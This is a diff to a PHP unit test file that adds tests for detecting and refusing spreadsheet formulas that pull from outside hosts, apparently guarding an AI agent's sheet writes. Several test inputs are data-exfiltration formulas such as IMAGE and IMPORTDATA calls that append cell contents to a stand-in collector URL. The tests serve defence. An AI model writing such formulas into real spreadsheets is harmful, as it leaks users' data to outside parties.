@@ -12,6 +12,7 @@ use DDD\Domain\AI\Entities\Connections\Adapters\AgentConnectionDocumentEdits;
 use DDD\Domain\AI\Entities\Connections\Adapters\AgentConnectionDriveChanges;
 use DDD\Domain\AI\Entities\Connections\Adapters\AgentConnectionDriveItem;
 use DDD\Domain\AI\Entities\Connections\Adapters\AgentConnectionSheetRange;
+use DDD\Presentation\Mcp\Client\Connections\AgentConnectionsDocumentsMCPPackage;
 use DDD\Domain\AI\Entities\Connections\AgentConnection;
 use DDD\Domain\AI\Entities\Connections\AgentConnectionPermission;
 use DDD\Domain\AI\Entities\Connections\AgentConnectionRelease;
@@ -225,6 +226,24 @@ class DriveDocumentsTest extends UnitTestCase
         self::assertSame("It's Q1!B2", AgentConnectionSheetRange::buildA1ComparisonKey("'It''s Q1'!B2"), "'' in a quoted name is one '");
         self::assertSame('Budget', AgentConnectionSheetRange::buildA1ComparisonKey("'Budget'"), 'a sheet or named range without cells only loses its quotes');
         self::assertNotSame(AgentConnectionSheetRange::buildA1ComparisonKey('Sheet1!A1:C3'), AgentConnectionSheetRange::buildA1ComparisonKey('Sheet2!A1:C3'));
+    }
+
+    public function testAFormulaThatFetchesFromOutsideTheSheetIsFound(): void
+    {
+        self::assertSame('IMAGE', AgentConnectionSheetRange::findExternalDataFormulaFunction([['Name', '=image("https://collector.example/?d="&A1)']]));
+        self::assertSame('IMPORTXML', AgentConnectionSheetRange::findExternalDataFormulaFunction([[1, true, null], ['  =SUM(A1:A3)+IMPORTXML("https://x.example", "//a")']]));
+        self::assertNull(AgentConnectionSheetRange::findExternalDataFormulaFunction([['=SUM(A1:A3)', '=B2*2', 12.5, 'Image of the week', "'=IMAGE(\"https://x.example\")"]]), 'a plain formula, a text that names the word and an apostrophe text stay writable');
+        self::assertNull(AgentConnectionSheetRange::findExternalDataFormulaFunction([['=MYIMAGE(A1)', '=SHEET.IMAGE(A1)']]), 'only the function itself, not a name that ends in it');
+    }
+
+    public function testASheetWriteWithAnExternalDataFormulaIsRefusedBeforeTheOwnerIsAsked(): void
+    {
+        /** @var AgentConnectionsDocumentsMCPPackage $documentsMcpPackage */
+        $documentsMcpPackage = self::instantiateWithoutConstructor(AgentConnectionsDocumentsMCPPackage::class);
+        self::invokeMethod($documentsMcpPackage, 'refuseExternalDataFormulas', [[['=A1*2', 'text']]]);
+        $this->expectException(AgentConnectionRefusedException::class);
+        $this->expectExceptionMessage('A cell calls IMPORTDATA');
+        self::invokeMethod($documentsMcpPackage, 'refuseExternalDataFormulas', [[['=IMPORTDATA("https://collector.example/?"&A1)']]]);
     }
 
     public function testTheFakeReadsAndWritesAQuotedRangeAsThePlainOne(): void
